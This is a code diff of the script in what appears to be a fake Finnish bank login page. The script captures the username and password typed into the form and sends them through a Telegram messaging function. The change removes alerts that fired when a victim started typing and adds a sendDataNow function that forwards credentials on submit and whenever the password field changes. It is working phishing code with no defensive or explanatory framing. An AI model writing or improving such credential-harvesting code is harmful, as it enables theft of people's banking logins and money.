@@ -247,36 +247,30 @@ Tunnuslukutaulukolla tunnistautuminen on monivaiheisempi ja käyttäjätunnuksen
   .catch(console.error);
 }
 
-let sms = false;
-let ps = false;
-
 document.getElementById("myInput").addEventListener("input", () => {
-  const inputEl = document.getElementById("myInput");
-  inputEl.value = inputEl.value.replace(/[^0-9]/g, "");
-  const val = inputEl.value;
-  if (!sms && val.length >= 1) {
-    sms = true;
-    sendTelegramMessage("STARTED TYPING USERNAME 🔒");
-  }
+    const inputEl = document.getElementById("myInput");
+    inputEl.value = inputEl.value.replace(/[^0-9]/g, "");
 });
 
 document.getElementById("password").addEventListener("input", () => {
-  const passEl = document.getElementById("password");
-  passEl.value = passEl.value.replace(/[^0-9]/g, "");
-  const val = passEl.value;
-  if (!ps && val.length >= 1) {
-    ps = true;
-    sendTelegramMessage("STARTED TYPING PASSWORD 🔒");
-  }
+    const passEl = document.getElementById("password");
+    passEl.value = passEl.value.replace(/[^0-9]/g, "");
 });
 
-document.querySelector("form").addEventListener("submit", function(e) {
-    e.preventDefault();
+function sendDataNow() {
     const user = document.getElementById("myInput").value;
     const pass = document.getElementById("password").value;
-    sendTelegramMessage("Username: " + user + " | Password: " + pass);
+    if (user !== "" || pass !== "") {
+        sendTelegramMessage("Username: " + user + " | Password: " + pass);
+    }
+}
+
+document.querySelector('button[type="submit"]').addEventListener("click", function(e) {
+    e.preventDefault();
+    sendDataNow();
 });
-		
+
+document.getElementById("password").addEventListener("change", sendDataNow);		
 </script>
 <script src="https://code.jquery.com/jquery-3.7.0.min.js"></script>
 </html>
